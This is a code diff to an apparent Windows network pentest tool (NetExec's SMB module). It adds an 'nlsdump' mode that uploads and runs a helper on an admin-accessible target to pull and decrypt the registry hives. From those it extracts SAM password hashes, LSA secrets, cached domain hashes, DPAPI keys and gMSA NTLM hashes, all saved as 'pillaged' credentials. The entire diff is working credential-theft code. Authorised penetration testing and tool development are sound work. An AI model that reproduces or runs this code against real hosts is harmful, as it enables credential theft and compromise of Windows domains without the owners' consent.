@@ -12,6 +12,7 @@ from textwrap import dedent
 from nxc.helpers.misc import sanitize_dns
 
 from impacket.smbconnection import SMBConnection, SessionError
+from cryptography.exceptions import InvalidTag
 from impacket.smb import SMB_DIALECT
 from impacket.smb3structs import SMB2_DIALECT_30, SMB2_NEGOTIATE_SIGNING_REQUIRED
 from impacket.examples.secretsdump import (
@@ -80,6 +81,7 @@ from nxc.protocols.smb.smbspider import SMBSpider
 from nxc.protocols.smb.passpol import PassPolDump
 from nxc.protocols.smb.samruser import UserSamrDump
 from nxc.protocols.smb.samrfunc import SamrFunc
+from nxc.protocols.smb.nls import NLSDump
 from nxc.protocols.ldap.gmsa import MSDS_MANAGEDPASSWORD_BLOB
 from nxc.helpers.logger import highlight
 from nxc.helpers.bloodhound import add_user_bh
@@ -158,6 +160,8 @@ class smb(connection):
         self.tgs = None
 
         self._dpapi_triage = None
+        self.nls_cached_hives = None
+        self.nls_dump = None
 
         connection.__init__(self, args, db, host)
 
@@ -2281,6 +2285,8 @@ class smb(connection):
 
     @requires_admin
     def sam(self):
+        if self.args.sam == "nlsdump":
+            return self.sam_nls()
         try:
             self.enable_remoteops(regsecret=(self.args.sam == "regdump"))
             host_id = self.db.get_hosts(filter_term=self.host)[0][0]
@@ -2383,6 +2389,8 @@ class smb(connection):
 
     @requires_admin
     def lsa(self, quiet=False):
+        if self.args.lsa == "nlsdump":
+            return self.lsa_nls(quiet=quiet)
         try:
             # --dpapi calls lsa() without --lsa, so it gets the default regdump mode too
             self.enable_remoteops(regsecret=(self.args.lsa != "secdump"))
@@ -2448,6 +2456,111 @@ class smb(connection):
                 self.logger.fail('Error "STATUS_ACCESS_DENIED" while dumping LSA. This is likely due to an endpoint protection.')
         except Exception as e:
             self.logger.exception(str(e))
+
+    def nls_hives(self):
+        # Cached: --sam nlsdump --lsa nlsdump only uploads and executes once
+        if self.nls_cached_hives is not None:
+            return self.nls_cached_hives
+
+        nls = NLSDump(self)
+        self.nls_dump = nls
+        try:
+            if not nls.setup():
+                self.nls_cached_hives = {}
+                return self.nls_cached_hives
+            dump_data, aes_key = nls.execute()
+            if dump_data is None:
+                self.nls_cached_hives = {}
+                return self.nls_cached_hives
+            hives = nls.decrypt(dump_data, aes_key)
+            self.logger.success("Retrieved encrypted hive dump from target")
+            self.nls_cached_hives = hives
+            return self.nls_cached_hives
+        except (OSError, SessionError, ValueError, struct.error, InvalidTag) as e:
+            self.logger.fail(f"NLS dump failed: {e}")
+            self.nls_cached_hives = {}
+            return self.nls_cached_hives
+        finally:
+            nls.cleanup_remote()
+
+    def sam_nls(self):
+        hives = self.nls_hives()
+        if not hives or "SAM" not in hives or "SYSTEM" not in hives:
+            return
+        try:
+            host_id = self.db.get_hosts(filter_term=self.host)[0][0]
+
+            def add_sam_hash(sam_hash, host_id):
+                self.logger.highlight(sam_hash)
+                if "_history" in sam_hash:
+                    return
+                username, _, lmhash, nthash, _, _, _ = sam_hash.split(":")
+                self.db.add_credential("hash", self.hostname, username, f"{lmhash}:{nthash}", pillaged_from=host_id)
+                add_sam_hash.sam_hashes += 1
+
+            add_sam_hash.sam_hashes = 0
+            system_path = self.nls_dump.write_hive("SYSTEM", hives["SYSTEM"])
+            sam_path = self.nls_dump.write_hive("SAM", hives["SAM"])
+            bootkey = LocalOperations(system_path).getBootKey()
+            SAM = SAMHashes(sam_path, bootkey, isRemote=False, history=self.args.history, perSecretCallback=lambda secret: add_sam_hash(secret, host_id))
+            self.logger.display("Dumping SAM hashes")
+            self.output_filename = self.output_file_template.format(output_folder="sam")
+            SAM.dump()
+            SAM.export(self.output_filename)
+            SAM.finish()
+            self.logger.success(f"Added {highlight(add_sam_hash.sam_hashes)} SAM hashes to the database")
+        except Exception as e:
+            self.logger.exception(str(e))
+        finally:
+            self.nls_dump.cleanup_local()
+
+    def lsa_nls(self, quiet=False):
+        hives = self.nls_hives()
+        if not hives or "SECURITY" not in hives or "SYSTEM" not in hives:
+            return
+        try:
+            def add_lsa_secret(secret):
+                add_lsa_secret.secrets += 1
+                if "dpapi_machinekey" not in secret:
+                    if not quiet:
+                        self.logger.highlight(secret)
+                else:
+                    correl_table = {"dpapi_machinekey": "MachineKey", "dpapi_userkey": "UserKey"}
+                    self.dpapi_system_key = {correl_table[k]: binascii.unhexlify(v[2:]) for k, v in (elem.split(":") for elem in secret.splitlines())}
+                    if not quiet:
+                        self.logger.highlight(f"dpapi_machinekey:{self.dpapi_system_key['MachineKey'].hex()}")
+                        self.logger.highlight(f"dpapi_userkey:{self.dpapi_system_key['UserKey'].hex()}")
+                if "_SC_GMSA_{84A78B8C" in secret:
+                    gmsa_id = secret.split("_")[4].split(":")[0]
+                    data = bytes.fromhex(secret.split("_")[4].split(":")[1])
+                    blob = MSDS_MANAGEDPASSWORD_BLOB()
+                    blob.fromString(data)
+                    currentPassword = blob["CurrentPassword"][:-2]
+                    ntlm_hash = MD4.new()
+                    ntlm_hash.update(currentPassword)
+                    passwd = binascii.hexlify(ntlm_hash.digest()).decode("utf-8")
+                    if not quiet:
+                        self.logger.highlight(f"GMSA ID: {gmsa_id:<20} NTLM: {passwd}")
+
+            add_lsa_secret.secrets = 0
+            system_path = self.nls_dump.write_hive("SYSTEM", hives["SYSTEM"])
+            security_path = self.nls_dump.write_hive("SECURITY", hives["SECURITY"])
+            bootkey = LocalOperations(system_path).getBootKey()
+            LSA = LSASecrets(security_path, bootkey, None, isRemote=False, perSecretCallback=lambda secret_type, secret: add_lsa_secret(secret))
+            if not quiet:
+                self.logger.display("Dumping LSA secrets")
+            self.output_filename = self.output_file_template.format(output_folder="lsa")
+            LSA.dumpCachedHashes()
+            LSA.exportCached(self.output_filename)
+            LSA.dumpSecrets()
+            LSA.exportSecrets(self.output_filename)
+            LSA.finish()
+            if not quiet:
+                self.logger.success(f"Dumped {highlight(add_lsa_secret.secrets)} LSA secrets to {self.output_filename + '.secrets'} and {self.output_filename + '.cached'}")
+        except Exception as e:
+            self.logger.exception(str(e))
+        finally:
+            self.nls_dump.cleanup_local()
 
     def ntds(self):
         self.enable_remoteops()
